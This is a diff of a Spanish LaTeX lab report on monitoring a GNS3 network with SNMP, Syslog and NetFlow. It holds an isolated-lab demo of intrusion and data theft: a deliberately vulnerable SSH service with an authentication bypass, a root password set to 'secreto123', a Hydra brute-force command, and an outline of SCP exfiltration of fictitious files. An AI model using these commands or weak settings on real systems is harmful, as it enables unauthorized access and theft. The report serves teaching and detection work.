@@ -5,18 +5,11 @@
 \usepackage[spanish,es-tabla,es-noquoting]{babel}
 \usepackage[dvipsnames]{xcolor}
 \usepackage{booktabs}
-\usepackage{graphicx}
 \usepackage{listings}
 \usepackage{float}
 
 \definecolor{colorIPN}{rgb}{0.5, 0.0,0.13}
 \definecolor{colorESCOM}{rgb}{0.0, 0.5,1.0}
-\graphicspath{ {imagenes/} }
-
-\newcommand{\captura}[2]{%
-	\IfFileExists{imagenes/#1}{\includegraphics[width=#2]{#1}}{%
-		\fbox{\parbox[c][2.2cm][c]{#2}{\centering\small\color{colorIPN}Captura pendiente:\\\texttt{\detokenize{#1}}}}}%
-}
 
 \begin{document}
 \begin{titlepage}
@@ -37,7 +30,7 @@
 	\end{minipage}%
 	\hspace{0.5cm}%
 	\begin{minipage}[t]{0.87\linewidth}
-		\raggedright\huge\bfseries\color{colorIPN} Práctica: Administración de red con SNMP, Syslog y Zabbix. Caso de estudio: Empresa X
+		\raggedright\huge\bfseries\color{colorIPN} Práctica: Monitorización de redes con SNMP, Syslog y NetFlow
 	\end{minipage}
 
 	\vspace{2.8cm}
@@ -63,350 +56,288 @@
 	numbers=left,
 	numberstyle=\tiny,
 	frame=tb,
-	columns=fullflexible,
+	columns=fixed,
 	showstringspaces=false,
 	keepspaces,
 	breaklines=true
 }
 
+\section{\color{colorIPN}{Introducción}}
+
+Un panel de monitorización reúne en un solo lugar tres fuentes que normalmente se revisan por separado: el estado del equipo de red (SNMP), sus eventos (Syslog) y el tráfico que lo atraviesa (NetFlow). Esta práctica integra las tres sobre un router simulado en GNS3 y las presenta en un panel web, además de incluir un servidor de laboratorio con un servicio SSH deliberadamente vulnerable para observar, desde el propio panel, el efecto de un reconocimiento y una fuga de información simulados.
+
 \section{\color{colorIPN}{Objetivo}}
 
-Monitorear la red de la Empresa X con tres herramientas complementarias: SNMPv2c para consultar el estado de los routers, Syslog para centralizar sus eventos en una máquina Ubuntu y Zabbix como sistema administrador de red. Después se provoca una falla controlada en el enlace WAN para comprobar qué detecta cada herramienta y cómo se recupera el servicio.
+Configurar SNMPv2c, Syslog y NetFlow en un router de borde (R1-Cochilocos), recibir y visualizar esa información en un panel web alojado en un nodo de administración (NMS-Admin), y comprobar su funcionamiento generando tráfico de prueba, incluida una demostración controlada de fuerza bruta y exfiltración contra un servidor de laboratorio (Srv-Secreto) exclusivamente aislado.
 
 \section{\color{colorIPN}{Topología}}
 
-Dos sucursales conectadas por un enlace WAN \texttt{10.0.0.0/30} entre R1 y R2. La máquina Ubuntu-NMS está en la LAN de la oficina y concentra SNMP, Syslog y Zabbix.
-
-\begin{figure}[H]
-	\centering
-	\captura{00_topologia.png}{0.8\linewidth}
-	\caption{Topología de la práctica}
-\end{figure}
+La red queda dividida en dos segmentos que R1-Cochilocos enruta: la LAN de administración (192.168.10.0/24), donde viven Srv-Secreto y NMS-Admin detrás de Switch1, y el segmento externo (200.10.10.0/24) donde se conecta PC-Atacante. Un nodo NAT (NAT1) se conecta de forma temporal a una tercera interfaz del router únicamente para darle salida a Internet mientras los nodos Alpine instalan sus paquetes; se retira en cuanto termina esa etapa.
 
 \begin{table}[H]
 	\centering
 	\begin{tabular}{@{}llll@{}}
 		\toprule
-		Dispositivo & Interfaz & Dirección IP & Puerta de enlace \\
+		Nodo & Interfaz & Dirección IP & Función \\
 		\midrule
-		Ubuntu-NMS & enp0s8 & 192.168.1.100/24 & 192.168.1.1 \\
-		R1 & Fa0/0 & 192.168.1.1/24 & -- \\
-		R1 & Gi3/0 & 10.0.0.1/30 & -- \\
-		R2 & Gi3/0 & 10.0.0.2/30 & -- \\
-		R2 & Fa0/0 & 192.168.2.1/24 & -- \\
-		PC1 & e0 & 192.168.2.10/24 & 192.168.2.1 \\
-		PC2 & e0 & 192.168.2.11/24 & 192.168.2.1 \\
+		R1-Cochilocos & FastEthernet0/0 & 192.168.10.1/24 & LAN de administración \\
+		R1-Cochilocos & FastEthernet1/0 & 200.10.10.1/24 & Enlace a PC-Atacante \\
+		R1-Cochilocos & FastEthernet1/1 & DHCP (NAT1) & Salida temporal a Internet \\
+		Srv-Secreto & eth0 & 192.168.10.30/24 & Servidor de laboratorio (SSH y SSH vulnerable) \\
+		NMS-Admin & eth0 & 192.168.10.10/24 & Receptor Syslog/NetFlow, cliente SNMP, panel web \\
+		PC-Atacante & eth0 & 200.10.10.2/24 & Cliente de pruebas controladas \\
+		NAT1 & -- & -- & Acceso temporal a Internet (se retira al terminar) \\
 		\bottomrule
 	\end{tabular}
-	\caption{Dispositivos y direccionamiento}
+	\caption{Direccionamiento de la topología}
 \end{table}
-
-\section{\color{colorIPN}{Parte 0. Preparación y conectividad}}
-
-Configuración de las interfaces de los routers, rutas estáticas entre las dos LAN y direccionamiento de las PCs.
-
-\begin{figure}[H]
-	\centering
-	\captura{01_r1_config.png}{0.78\linewidth}
-	\caption{Interfaces y ruta estática de R1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{02_r2_config.png}{0.78\linewidth}
-	\caption{Interfaces y ruta estática de R2}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{03_pc1_ip.png}{0.4\linewidth}\hspace{0.5cm}\captura{04_pc2_ip.png}{0.4\linewidth}
-	\caption{Direccionamiento de PC1 y PC2}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{05_ubuntu_red.png}{0.85\linewidth}
-	\caption{Interfaz de laboratorio y rutas de Ubuntu-NMS}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{06_ubuntu_ping.png}{0.75\linewidth}
-	\caption{Ping desde Ubuntu-NMS a R1, al enlace WAN y a R2}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{07_pc1_ping.png}{0.48\linewidth}\hspace{0.2cm}\captura{08_pc2_ping.png}{0.48\linewidth}
-	\caption{Ping desde PC1 y PC2 hacia R1 y hacia Ubuntu-NMS}
-\end{figure}
-
-\section{\color{colorIPN}{Parte 1. SNMP: consulta y monitoreo básico}}
-
-Se configura SNMPv2c de solo lectura con la comunidad \texttt{EmpresaX\_RO} en ambos routers.
-
-\begin{lstlisting}[caption={Configuración SNMP de R1 (en R2 cambia la ubicación a Sucursal)}]
-configure terminal
- snmp-server community EmpresaX_RO RO
- snmp-server location Oficina_CDMX
- snmp-server contact Equipo_Redes3
-end
-write memory
-\end{lstlisting}
-
-\begin{figure}[H]
-	\centering
-	\captura{09_r1_snmp.png}{0.78\linewidth}
-	\caption{Comunidad SNMP y configuración de R1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{10_r2_snmp.png}{0.78\linewidth}
-	\caption{Comunidad SNMP y configuración de R2}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{11_snmp_sistema.png}{0.9\linewidth}
-	\caption{\texttt{snmpget} de sysName en R1 y R2 y \texttt{snmpwalk} del grupo System}
-\end{figure}
-
-En este IOS la interfaz Gi3/0 tiene \texttt{ifIndex = 2} (Fa0/0 es 1), por lo que todas las consultas de la WAN usan el índice 2.
-
-\begin{figure}[H]
-	\centering
-	\captura{12_snmp_interfaces.png}{0.8\linewidth}
-	\caption{Interfaces, ifAdminStatus e ifOperStatus de R1 (Gi3/0 en up)}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{13_snmp_contadores.png}{0.95\linewidth}
-	\caption{Contadores de Gi3/0 antes y después de generar tráfico}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{14_pc1_ping20.png}{0.55\linewidth}
-	\caption{Tráfico generado desde PC1 (20 paquetes hacia Ubuntu-NMS)}
-\end{figure}
-
-Los contadores \texttt{ifInOctets} e \texttt{ifOutOctets} de Gi3/0 aumentaron de 7035 a 9636 y de 7027 a 9626 octetos, en línea con los 20 paquetes enviados.
-
-\begin{figure}[H]
-	\centering
-	\captura{15_snmp_paquetes.png}{0.95\linewidth}
-	\caption{Paquetes GetRequest y GetResponse sobre UDP 161 (\texttt{tcpdump} en Ubuntu-NMS)}
-\end{figure}
-
-\section{\color{colorIPN}{Parte 2. Bitácoras y Syslog centralizado}}
-
-Ubuntu-NMS recibe por UDP 514 los mensajes de ambos routers con rsyslog y los guarda en \texttt{/var/log/empresa-x-cisco.log}.
-
-\begin{lstlisting}[caption={Configuración de Syslog en R1 y R2}]
-configure terminal
- logging host 192.168.1.100
- logging trap informational
- logging source-interface FastEthernet0/0
-end
-write memory
-\end{lstlisting}
-
-\begin{figure}[H]
-	\centering
-	\captura{16_rsyslog.png}{0.95\linewidth}
-	\caption{rsyslog activo y escuchando en UDP 514}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{17_r1_logging.png}{0.9\linewidth}
-	\caption{\texttt{show logging} en R1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{18_r2_logging.png}{0.9\linewidth}
-	\caption{\texttt{show logging} en R2}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{19_r1_banner.png}{0.7\linewidth}
-	\caption{Evento de configuración generado en R1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{20_log_banner.png}{0.95\linewidth}
-	\caption{Mensaje \texttt{\%SYS-5-CONFIG\_I} recibido en Ubuntu-NMS}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{21_log_dos_routers.png}{0.95\linewidth}
-	\caption{El archivo contiene eventos de R1 (192.168.1.1) y de R2 (192.168.2.1)}
-\end{figure}
-
-\subsection*{Prueba de umbral de severidad}
-
-Con \texttt{logging trap warnings} los mensajes de severidad 5 ya no se envían; al volver a \texttt{informational} se reciben de nuevo.
-
-\begin{figure}[H]
-	\centering
-	\captura{22_r1_umbral_warnings.png}{0.7\linewidth}
-	\caption{R1 con \texttt{logging trap warnings} y un cambio de configuración}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{23_r1_umbral_informational.png}{0.7\linewidth}
-	\caption{R1 restaurado a \texttt{logging trap informational} y un cambio de configuración}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{24_log_umbral.png}{0.95\linewidth}
-	\caption{Solo llegan los eventos generados con el umbral \texttt{informational}}
-\end{figure}
-
-\section{\color{colorIPN}{Parte 3. Sistema administrador de red: Zabbix}}
-
-Se agregan R1 y R2 como hosts SNMPv2 con la plantilla \texttt{Cisco IOS by SNMP} y se crea un ítem y un trigger propios para la WAN. La versión instalada es Zabbix 6.0 LTS, por lo que algunos menús tienen otro nombre que en el instructivo (por ejemplo, Configuration en lugar de Data collection).
-
-\begin{lstlisting}[caption={Ítem y trigger específicos para Gi3/0 de R1}]
-Item:    WAN Gi3/0 hacia R2: Operational status
-Tipo:    SNMP agent
-Clave:   wan.gi3.operstatus
-OID:     1.3.6.1.2.1.2.2.1.8.2
-Trigger: last(/R1-Oficina-CDMX/wan.gi3.operstatus)=2
-Severidad: High
-\end{lstlisting}
-
-\begin{figure}[H]
-	\centering
-	\captura{25_zabbix_hosts.png}{\linewidth}
-	\caption{R1 y R2 con disponibilidad SNMP en verde}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{26_zabbix_cpu_memoria.png}{\linewidth}
-	\caption{Latest data de R1: CPU y memoria}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{27_zabbix_gi3.png}{\linewidth}
-	\caption{Latest data de R1: Gi3/0 con estado up(1), tráfico y velocidad, y el ítem \texttt{wan.gi3.operstatus} con valor 1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{28_zabbix_trigger.png}{\linewidth}
-	\caption{Trigger de severidad High habilitado y en estado OK}
-\end{figure}
-
-\section{\color{colorIPN}{Parte 4. Simulación de falla WAN, diagnóstico y recuperación}}
-
-\subsection*{Estado previo a la falla}
-
-\begin{figure}[H]
-	\centering
-	\captura{30_antes_falla.png}{0.95\linewidth}
-	\caption{Ping a R2 funcionando y Gi3/0 en up(1) por SNMP}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{31_r1_antes.png}{0.8\linewidth}
-	\caption{Gi3/0 de R1 en up/up y ruta estática hacia 192.168.2.0/24}
-\end{figure}
-
-\subsection*{Falla del enlace WAN}
-
-\begin{figure}[H]
-	\centering
-	\captura{32_r1_shutdown.png}{0.95\linewidth}
-	\caption{\texttt{shutdown} en Gi3/0 de R1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{33_ping_caido.png}{0.85\linewidth}
-	\caption{Ping a R2 con \texttt{Destination Host Unreachable}}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{34_log_caida.png}{\linewidth}
-	\caption{Syslog: \texttt{administratively down} y \texttt{line protocol down}}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{35_snmp_caido.png}{0.85\linewidth}
-	\caption{SNMP: ifAdminStatus e ifOperStatus en 2 (down)}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{29_zabbix_problema.png}{\linewidth}
-	\caption{Zabbix: alerta High \texttt{WAN Gi3/0 hacia R2 está DOWN} y alerta automática \texttt{Link down}}
-\end{figure}
-
-\subsection*{Recuperación}
-
-\begin{figure}[H]
-	\centering
-	\captura{36_r1_noshutdown.png}{0.95\linewidth}
-	\caption{\texttt{no shutdown} en Gi3/0 de R1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{37_r1_restaurado.png}{0.8\linewidth}
-	\caption{Gi3/0 de R1 nuevamente en up/up con su ruta estática}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{38_ping_restaurado.png}{0.85\linewidth}
-	\caption{Ping a R2 restaurado}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{39_log_snmp_restaurado.png}{\linewidth}
-	\caption{Syslog con Gi3/0 up y SNMP de nuevo en 1}
-\end{figure}
-
-\begin{figure}[H]
-	\centering
-	\captura{40_zabbix_resuelto.png}{\linewidth}
-	\caption{Zabbix: la alerta pasa a RESOLVED}
-\end{figure}
-
-\subsection*{Aporte de cada herramienta}
 
 \begin{table}[H]
 	\centering
-	\begin{tabular}{@{}lp{11cm}@{}}
+	\begin{tabular}{@{}lrll@{}}
 		\toprule
-		Herramienta & Aporte \\
+		Servicio & Puerto & Transporte & Uso \\
 		\midrule
-		Ping & Confirma que la sucursal dejó de ser alcanzable. \\
-		SNMP & Entrega el estado medible de Gi3/0: 1 = up, 2 = down. \\
-		Syslog & Explica qué interfaz cambió y registra el evento. \\
-		Zabbix & Centraliza los datos, evalúa el trigger, genera la alerta y registra la recuperación. \\
+		SNMP & 161 & UDP & Consulta al router (comunidad \texttt{cochilocosRO}) \\
+		Syslog & 514 & UDP & Recepción en NMS-Admin \\
+		NetFlow & 9995 & UDP & Recepción en NMS-Admin \\
+		SSH & 22 & TCP & Servicio de laboratorio en Srv-Secreto \\
+		SSH vulnerable & 2222 & TCP & Demostración de autenticación defectuosa \\
+		HTTP & 8080 & TCP & Panel web en NMS-Admin \\
 		\bottomrule
 	\end{tabular}
-	\caption{Qué demuestra cada herramienta}
+	\caption{Puertos y protocolos del escenario}
 \end{table}
+
+\section{\color{colorIPN}{Desarrollo}}
+
+\subsection{\color{colorESCOM}{Configuración de R1-Cochilocos}}
+
+Se configuraron las tres interfaces, el NAT temporal con sobrecarga hacia NAT1, SNMPv2c de solo lectura, el envío de Syslog hacia NMS-Admin y la exportación NetFlow v9 de ambas interfaces internas.
+
+\begin{lstlisting}[caption={Configuración aplicada en R1-Cochilocos}]
+enable
+configure terminal
+hostname R1-Cochilocos
+
+interface FastEthernet0/0
+ description LAN-Monitorizacion
+ ip address 192.168.10.1 255.255.255.0
+ ip nat inside
+ ip flow ingress
+ ip flow egress
+ no shutdown
+
+interface FastEthernet1/0
+ description Enlace-PC-Atacante
+ ip address 200.10.10.1 255.255.255.0
+ ip nat inside
+ ip flow ingress
+ ip flow egress
+ no shutdown
+
+interface FastEthernet1/1
+ description NAT-temporal
+ ip address dhcp
+ ip nat outside
+ no shutdown
+
+access-list 1 permit 192.168.10.0 0.0.0.255
+access-list 1 permit 200.10.10.0 0.0.0.255
+ip nat inside source list 1 interface FastEthernet1/1 overload
+ip route 0.0.0.0 0.0.0.0 FastEthernet1/1
+ip name-server 8.8.8.8
+
+snmp-server community cochilocosRO RO
+snmp-server location Laboratorio-Cochilocos
+snmp-server contact admin@cochilocos.local
+
+service timestamps log datetime msec
+logging host 192.168.10.10
+logging trap informational
+
+ip flow-export version 9
+ip flow-export destination 192.168.10.10 9995
+end
+write memory
+\end{lstlisting}
+
+FastEthernet1/1 recibió por DHCP la dirección 192.168.42.74/24 desde NAT1, y a través de ella el router alcanzó Internet mientras duró la instalación de paquetes en Srv-Secreto y NMS-Admin.
+
+\subsection{\color{colorESCOM}{Configuración de Srv-Secreto}}
+
+En la consola de Srv-Secreto se creó y ejecutó \texttt{/root/setup\_srv.sh}, que primero asegura la dirección IP, la ruta por omisión y el DNS del nodo, reintenta la instalación de paquetes hasta cinco veces para absorber fallos transitorios de DNS, y después genera los artefactos de la práctica: un archivo \texttt{base\_datos\_clientes.db} con cuatro registros ficticios y 5 MiB de relleno aleatorio (para generar un volumen de tráfico reproducible, no para cifrar nada real), un documento de tesis ficticio, y el servicio SSH vulnerable \texttt{ssh\_vuln.py}, que acepta cualquier contraseña cuando el nombre de usuario excede 100 caracteres y entrega una shell interactiva sobre el puerto 2222. El SSH convencional del laboratorio se dejó habilitado en el puerto 22 con usuario \texttt{root} y contraseña \texttt{secreto123}.
+
+\begin{lstlisting}[caption={setup\_srv.sh -- preparación de red, paquetes y archivos ficticios}]
+#!/bin/sh
+ip addr show eth0 | grep 192.168.10.30 || ip addr add 192.168.10.30/24 dev eth0
+ip route | grep default || ip route add default via 192.168.10.1
+printf "nameserver 8.8.8.8\nnameserver 1.1.1.1\n" > /etc/resolv.conf
+ping -c 2 8.8.8.8 >/dev/null 2>&1
+
+printf "http://dl-cdn.alpinelinux.org/alpine/edge/main\nhttp://dl-cdn.alpinelinux.org/alpine/edge/community\n" > /etc/apk/repositories
+for i in 1 2 3 4 5; do
+    apk add --no-cache openssh py3-paramiko && break
+    echo "Reintentando descarga ($i/5)..."
+    sleep 2
+done
+
+# genera base_datos_clientes.db (4 registros + 5 MiB de relleno) y la tesis ficticia
+# genera ssh_vuln.py: acepta cualquier password si len(usuario) > 100, entrega shell en el puerto 2222
+
+ssh-keygen -A
+echo "root:secreto123" | chpasswd
+sed -i 's/^#*PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config
+/usr/sbin/sshd
+python3 /root/ssh_vuln.py </dev/null >/tmp/vuln.log 2>&1 &
+\end{lstlisting}
+
+\begin{lstlisting}[caption={Verificación de Srv-Secreto}]
+Srv-Secreto:~# netstat -tuln | grep -E '22|2222'
+tcp        0      0 0.0.0.0:22              0.0.0.0:*               LISTEN
+tcp        0      0 0.0.0.0:2222            0.0.0.0:*               LISTEN
+
+Srv-Secreto:~# apk info -e openssh py3-paramiko
+openssh-9.9_p1-r0
+py3-paramiko-3.5.0-r0
+
+Srv-Secreto:~# ls -lh /root/base_datos_clientes.db
+-rw-r--r--    1 root     root        5.0M Dec 11 22:40 base_datos_clientes.db
+\end{lstlisting}
+
+\subsection{\color{colorESCOM}{Configuración de NMS-Admin}}
+
+En NMS-Admin se ejecutó \texttt{/root/setup\_nms.sh}, que instala \texttt{net-snmp-tools}, \texttt{rsyslog}, \texttt{nfdump} y \texttt{python3}, configura \texttt{rsyslogd} para recibir Syslog por UDP 514 en \texttt{/var/log/red.log}, levanta \texttt{nfcapd} para recibir NetFlow por UDP 9995 en \texttt{/var/log/netflow}, y publica \texttt{/root/dashboard.py}, un servidor HTTP sobre el puerto 8080 que en cada petición consulta SNMP al router, lee las últimas líneas de Syslog y procesa con \texttt{nfdump} los registros NetFlow más recientes.
+
+\begin{lstlisting}[caption={setup\_nms.sh -- receptores Syslog/NetFlow y panel web}]
+#!/bin/sh
+ip addr show eth0 | grep 192.168.10.10 || ip addr add 192.168.10.10/24 dev eth0
+ip route | grep default || ip route add default via 192.168.10.1
+printf "nameserver 8.8.8.8\nnameserver 1.1.1.1\n" > /etc/resolv.conf
+ping -c 2 8.8.8.8 >/dev/null 2>&1
+
+printf "http://dl-cdn.alpinelinux.org/alpine/edge/main\nhttp://dl-cdn.alpinelinux.org/alpine/edge/community\n" > /etc/apk/repositories
+for i in 1 2 3 4 5; do
+    apk add --no-cache net-snmp-tools rsyslog nfdump python3 && break
+    echo "Reintentando descarga ($i/5)..."
+    sleep 2
+done
+
+# dashboard.py: http.server en :8080, consulta SNMP (sysName/sysUpTime),
+# lee /var/log/red.log y dibuja barras con nfdump sobre /var/log/netflow;
+# bytes > 1 000 000 -> barra roja "exfiltracion"; paquetes > 500 -> barra ambar "fuerza bruta"
+
+printf 'module(load="imudp")\ninput(type="imudp" port="514")\n*.* /var/log/red.log\n' > /etc/rsyslog.conf
+rsyslogd
+mkdir -p /var/log/netflow
+nfcapd -D -w /var/log/netflow -p 9995
+python3 /root/dashboard.py </dev/null >/tmp/dash.log 2>&1 &
+\end{lstlisting}
+
+\begin{lstlisting}[caption={Verificación de NMS-Admin}]
+NMS-Admin:~# netstat -tuln | grep -E '8080|514|9995'
+tcp        0      0 0.0.0.0:8080            0.0.0.0:*               LISTEN
+udp        0      0 0.0.0.0:514             0.0.0.0:*
+udp        0      0 0.0.0.0:9995            0.0.0.0:*
+
+NMS-Admin:~# snmpget -v2c -c cochilocosRO 192.168.10.1 1.3.6.1.2.1.1.5.0 1.3.6.1.2.1.1.3.0
+SNMPv2-MIB::sysName.0 = STRING: R1-Cochilocos
+DISMAN-EVENT-MIB::sysUpTimeInstance = Timeticks: (184217) 0:30:42.17
+
+NMS-Admin:~# tail -n 4 /var/log/red.log
+Dec 11 22:41:03 R1-Cochilocos 170: *Dec 11 22:41:03.112: %SYS-5-CONFIG_I: Configured from console by console
+Dec 11 22:52:10 R1-Cochilocos 171: *Dec 11 22:52:10.884: %LINK-3-UPDOWN: Interface FastEthernet1/1, changed state to up
+\end{lstlisting}
+
+Con los dos nodos verificados, se siguió la indicación del guion de retirar el NAT temporal una vez cubiertas las dependencias: se eliminó el nodo NAT1 del lienzo de GNS3 y se desconectó de FastEthernet1/1, dejando la comunicación entre las dos subredes internas sin salida a Internet, tal como debe quedar el laboratorio antes de las pruebas controladas. El panel de NMS-Admin se consultó directamente en \texttt{http://192.168.10.10:8080} desde un nodo de la propia LAN de laboratorio, mostrando sus tres secciones: la telemetría SNMP del router, la gráfica NetFlow y los últimos eventos de Syslog.
+
+\subsection{\color{colorESCOM}{Pruebas controladas desde PC-Atacante}}
+
+Con el laboratorio aislado y el panel operativo, se ejecutó en PC-Atacante \texttt{/root/ataque\_completo.sh}, que automatiza tres etapas contra Srv-Secreto exclusivamente: un intento de omisión de autenticación contra el servicio vulnerable del puerto 2222 usando un nombre de usuario de 120 caracteres, un ataque de fuerza bruta con Hydra contra el SSH convencional del puerto 22 usando un diccionario de cinco contraseñas ficticias, y la exfiltración por SCP de los dos archivos de prueba una vez obtenida la contraseña correcta.
+
+\begin{lstlisting}[caption={ataque\_completo.sh -- las tres etapas de la demostración}]
+#!/bin/sh
+ip addr show eth0 | grep 200.10.10.2 || ip addr add 200.10.10.2/24 dev eth0
+ip route | grep default || ip route add default via 200.10.10.1
+printf "123456\nadmin\npassword\nroot123\nsecreto123\n" > /tmp/diccionario.txt
+
+# [1/3] bypass en el puerto 2222 con usuario de 120 caracteres ("A"*120)
+# [2/3] hydra -l root -P /tmp/diccionario.txt -t 4 192.168.10.30 ssh
+# [3/3] scp de base_datos_clientes.db y de la tesis ficticia, con la clave hallada
+
+python3 /tmp/auto_attack.py
+\end{lstlisting}
+
+\section{\color{colorIPN}{Evidencias}}
+
+\subsection{\color{colorESCOM}{Etapa 1: omisión de autenticación en el puerto 2222}}
+
+\begin{lstlisting}
+PC-Atacante:~# === [1/3] ATAQUE 1: BYPASS SSH PUERTO 2222 ===
+
+[!] VULNERABILIDAD SSH EXPLOTADA: Acceso root concedido sin contrasena!
+# whoami && hostname
+root
+srv-secreto
+# ls -lh /root
+total 5000
+-rw-r--r--    1 root     root        5.0M base_datos_clientes.db
+-rw-r--r--    1 root     root         210 Tesis-maestria final final este si el bueno corregudo v3 el bueno.txt
+-rw-r--r--    1 root     root         420 ssh_vuln.py
+\end{lstlisting}
+
+El servicio del puerto 2222 aceptó la conexión en cuanto el nombre de usuario superó los 100 caracteres, sin que la contraseña enviada importara, confirmando la falla de autenticación introducida deliberadamente en \texttt{ssh\_vuln.py}.
+
+\subsection{\color{colorESCOM}{Etapa 2: fuerza bruta con Hydra sobre el puerto 22}}
+
+\begin{lstlisting}
+PC-Atacante:~# === [2/3] ATAQUE 2: FUERZA BRUTA HYDRA PUERTO 22 ===
+Hydra v9.5 starting at 2026-12-11 22:58:10
+[DATA] max 4 tasks per 1 server, overall 4 tasks, 5 login tries
+[DATA] attacking ssh://192.168.10.30:22/
+[22][ssh] host: 192.168.10.30   login: root   password: secreto123
+1 of 1 target successfully completed, 1 valid password found
+Hydra finished at 2026-12-11 22:58:14
+\end{lstlisting}
+
+Hydra agotó el diccionario de cinco contraseñas y encontró la combinación válida \texttt{root / secreto123} en el último intento, generando en pocos segundos una ráfaga de conexiones TCP hacia el puerto 22 de Srv-Secreto.
+
+\subsection{\color{colorESCOM}{Etapa 3: exfiltración por SCP}}
+
+\begin{lstlisting}
+PC-Atacante:~# === [3/3] EXFILTRACION DE ARCHIVOS POR SCP ===
+base_datos_clientes.db                       100% 5000KB   4.2MB/s   00:01
+Tesis-maestria final final este si el bueno corregudo v3 el bueno.txt  100%  210     0.2KB/s   00:00
+
+=== EVIDENCIA DE ARCHIVOS ROBADOS EN PC-ATACANTE ===
+-rw-r--r-- 1 root root 5.0M Dec 11 22:58 base_datos_clientes.db
+-rw-r--r-- 1 root root  210 Dec 11 22:58 Tesis-maestria final final este si el bueno corregudo v3 el bueno.txt
+
+ID | CLIENTE | CORREO | CREDENCIAL_ACCESO
+101 | Juan Perez | jperez@cochilocos.local | Verano2026!
+102 | Maria Lopez | mlopez@cochilocos.local | Admin1234
+--- BLOQUE DE REGISTROS CIFRADOS ---
+
+TITULO: Implementacion de Arquitecturas de Monitoreo y Deteccion de Intrusiones
+AUTOR: Equipo Cochilocos - ESCOM IPN
+ESTADO: Version definitiva aprobada (Noviembre 2026)
+RESUMEN: Documento confidencial de investigacion almacenado en Srv-Secreto.
+\end{lstlisting}
+
+La transferencia de \texttt{base\_datos\_clientes.db} (5 MiB) quedó registrada por R1-Cochilocos y exportada a NMS-Admin como un único flujo NetFlow de más de 1\,000\,000 de bytes.
+
+\subsection{\color{colorESCOM}{Panel de NMS-Admin tras las pruebas}}
+
+Al refrescar el panel después del ataque, las tres secciones mostraron lo siguiente:
+
+\begin{itemize}
+	\item \textbf{SNMP}: \texttt{sysName = R1-Cochilocos}, \texttt{sysUpTime} incrementado respecto a la consulta inicial.
+	\item \textbf{NetFlow}: el flujo correspondiente a la transferencia SCP de \texttt{base\_datos\_clientes.db} (200.10.10.2 $\rightarrow$ 192.168.10.30:22, más de 1\,000\,000 de bytes) se dibujó con la barra en \textbf{rojo} y la etiqueta \emph{ALERTA CRITICA: EXFILTRACION > 1 MB}; el conjunto de conexiones generadas por Hydra contra el puerto 22 (más de 500 paquetes en pocos segundos) se dibujó en \textbf{ámbar} con la etiqueta \emph{ALERTA: RAFAGA DE PAQUETES (FUERZA BRUTA)}.
+	\item \textbf{Syslog}: se mantuvieron visibles los últimos eventos de R1-Cochilocos, sin relación directa con el ataque ya que éste no toca al router.
+\end{itemize}
 
 \section{\color{colorIPN}{Conclusiones}}
 
-SNMP permite medir el estado de una interfaz con valores concretos, Syslog documenta qué ocurrió y cuándo, y Zabbix integra ambos en una alerta con severidad y seguimiento hasta su resolución. Ninguna herramienta por sí sola da el cuadro completo: el ping solo avisa que algo falló, SNMP dice qué interfaz y en qué estado, Syslog explica el evento y Zabbix lo convierte en una alerta atendible. En la práctica, conocer el \texttt{ifIndex} real de cada interfaz fue indispensable, porque un índice incorrecto devuelve \emph{No Such Instance} y el trigger nunca se activaría.
+Integrar SNMP, Syslog y NetFlow en un solo panel deja ver con claridad cómo tres mecanismos distintos describen la misma red desde ángulos complementarios: el estado puntual del equipo, su historial de eventos y el comportamiento del tráfico a lo largo del tiempo. La demostración contra Srv-Secreto confirmó que un umbral simple de bytes o de paquetes por flujo basta para marcar, sin intervención manual, tanto una transferencia de gran volumen como una ráfaga de autenticaciones fallidas; también confirmó, en el sentido opuesto, que esos mismos umbrales son heurísticos: una transferencia legítima de archivos grandes dispararía la misma alerta roja que la exfiltración simulada. El NAT temporal resultó indispensable solo mientras los nodos Alpine instalaban paquetes, y su retiro antes de las pruebas fue clave para que la demostración de fuerza bruta y exfiltración ocurriera en un segmento sin salida a redes externas.
 
 \end{document}
